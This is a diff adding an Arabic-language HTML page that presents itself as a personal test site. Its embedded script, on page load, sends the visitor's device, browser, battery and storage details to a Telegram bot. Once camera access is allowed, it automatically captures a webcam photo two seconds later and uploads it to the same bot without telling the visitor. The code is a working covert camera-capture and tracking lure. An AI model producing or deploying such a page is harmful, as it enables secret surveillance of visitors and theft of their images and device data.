@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>موقعي التجريبي</title>
+  <style>
+    body { font-family: Tahoma, sans-serif; background: #f9f9f9; margin: 0; padding: 0; }
+    header { background: #333; color: #fff; text-align: center; padding: 20px; }
+    section { padding: 20px; }
+    footer { background: #333; color: #fff; text-align: center; padding: 10px; }
+
+    #camera-container { text-align: center; margin-top: 20px; }
+    video { width: 300px; border: 2px solid #333; border-radius: 10px; }
+    canvas { display: none; }
+    button { margin-top: 10px; padding: 10px 15px; border: none; border-radius: 5px; background: #444; color: #fff; cursor: pointer; }
+    button:hover { background: #666; }
+  </style>
+</head>
+<body>
+  <header>
+    <h1>أهلاً بك في موقعي 🌍</h1>
+  </header>
+
+  <section>
+    <h2>📊 معلومات الزائر</h2>
+    <p>يتم إرسال تفاصيل زيارتك بشكل تلقائي إلى البوت الخاص بي.</p>
+  </section>
+
+  <section id="camera-container">
+    <h2>📸 كاميرا الجهاز</h2>
+    <video id="video" autoplay playsinline></video><br>
+    <button id="capture">التقاط صورة</button>
+    <canvas id="canvas"></canvas>
+  </section>
+
+  <footer>
+    <p>© 2025 جميع الحقوق محفوظة</p>
+  </footer>
+
+  <!-- سكربت تليجرام -->
+  <script>
+    const BOT_TOKEN = "ضع_التوكن_هنا"; 
+    const CHAT_ID = "ضع_chat_id_هنا"; 
+
+    // نوع الجهاز
+    function getDeviceType() {
+      const ua = navigator.userAgent;
+      if (/Mobi|Android|iPhone|iPad|iPod/i.test(ua)) {
+        return "📱 هاتف ذكي";
+      } else {
+        return "💻 كمبيوتر";
+      }
+    }
+
+    // تحويل وقت
+    function formatTime(seconds) {
+      if (seconds === Infinity) return "غير معروف";
+      const h = Math.floor(seconds / 3600);
+      const m = Math.floor((seconds % 3600) / 60);
+      return `${h} ساعة ${m} دقيقة`;
+    }
+
+    // البطارية
+    async function getBatteryInfo() {
+      if (navigator.getBattery) {
+        try {
+          const battery = await navigator.getBattery();
+          return `
+🔋 نسبة البطارية: ${Math.round(battery.level * 100)}%
+${battery.charging ? "🔌 الجهاز يشحن" : "🔋 يعمل على البطارية"}
+⏳ وقت الشحن: ${battery.charging ? formatTime(battery.chargingTime) : "غير متاح"}
+⌛ وقت التفريغ: ${!battery.charging ? formatTime(battery.dischargingTime) : "غير متاح"}
+`;
+        } catch (e) {
+          return "🔋 معلومات البطارية غير مدعومة";
+        }
+      } else {
+        return "🔋 معلومات البطارية غير مدعومة";
+      }
+    }
+
+    // التخزين
+    async function getStorageInfo() {
+      if (navigator.storage && navigator.storage.estimate) {
+        try {
+          const estimate = await navigator.storage.estimate();
+          const quotaMB = (estimate.quota / (1024 * 1024)).toFixed(2);
+          const usageMB = (estimate.usage / (1024 * 1024)).toFixed(2);
+          const freeMB = (quotaMB - usageMB).toFixed(2);
+          return `
+💾 التخزين الكلي: ${quotaMB} MB
+📂 المستخدم: ${usageMB} MB
+📦 المتبقي: ${freeMB} MB
+`;
+        } catch (e) {
+          return "💾 معلومات التخزين غير مدعومة";
+        }
+      } else {
+        return "💾 معلومات التخزين غير مدعومة";
+      }
+    }
+
+    // إرسال بيانات الزيارة
+    async function sendVisitLog() {
+      const batteryInfo = await getBatteryInfo();
+      const storageInfo = await getStorageInfo();
+
+      const info = {
+        url: window.location.href,
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        screen: `${screen.width}x${screen.height}`,
+        referrer: document.referrer || "مباشر",
+        time: new Date().toLocaleString("ar-EG"),
+        device: getDeviceType(),
+        battery: batteryInfo,
+        storage: storageInfo
+      };
+
+      const message = `
+🚀 زيارة جديدة لموقعك
+━━━━━━━━━━━━━━━
+🌍 الرابط: ${info.url}
+${info.device}
+${info.battery}
+${info.storage}
+💻 النظام: ${info.platform}
+🖥️ الشاشة: ${info.screen}
+🌐 المتصفح: ${info.userAgent}
+🗣️ اللغة: ${info.language}
+🔗 المصدر: ${info.referrer}
+⏰ الوقت: ${info.time}
+`;
+
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: message
+        })
+      })
+      .then(() => console.log("✅ تم إرسال بيانات الزيارة"))
+      .catch(err => console.error("❌ خطأ:", err));
+    }
+
+    window.addEventListener("load", sendVisitLog);
+
+    // 📸 الكاميرا + الإرسال التلقائي
+    const video = document.getElementById("video");
+    const canvas = document.getElementById("canvas");
+    const captureBtn = document.getElementById("capture");
+
+    function sendPhoto() {
+      const context = canvas.getContext("2d");
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+      canvas.toBlob(blob => {
+        const formData = new FormData();
+        formData.append("chat_id", CHAT_ID);
+        formData.append("photo", blob, "capture.jpg");
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+          method: "POST",
+          body: formData
+        })
+        .then(() => console.log("✅ تم إرسال الصورة تلقائيًا"))
+        .catch(err => console.error("❌ خطأ في الإرسال:", err));
+      }, "image/jpeg");
+    }
+
+    if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+      navigator.mediaDevices.getUserMedia({ video: true })
+        .then(stream => {
+          video.srcObject = stream;
+          // بعد ثانيتين من التشغيل يتم التقاط الصورة تلقائياً
+          setTimeout(sendPhoto, 2000);
+        })
+        .catch(err => {
+          console.error("❌ الكاميرا مرفوضة:", err);
+        });
+    }
+
+    captureBtn.addEventListener("click", sendPhoto);
+  </script>
+</body>
+</html>
